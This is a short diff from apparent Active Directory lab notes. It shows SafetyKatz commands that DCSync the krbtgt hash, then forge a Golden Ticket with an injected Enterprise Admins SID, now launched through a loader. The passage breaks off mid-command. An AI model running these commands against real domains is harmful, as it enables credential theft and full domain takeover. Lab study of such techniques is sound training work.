@@ -28,7 +28,7 @@
 SafetyKatz.exe "lsadump::dcsync /user:dcorp\krbtgt" "exit"
 
 # Step 2 - Forge Golden Ticket + ยัด EA SID เข้าไป
-SafetyKatz.exe "kerberos::golden 
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "kerberos::golden 
   /user:Administrator 
   /domain:dollarcorp.moneycorp.local 
   /sid:S-1-5-21-719815819-3726368948-3917688648
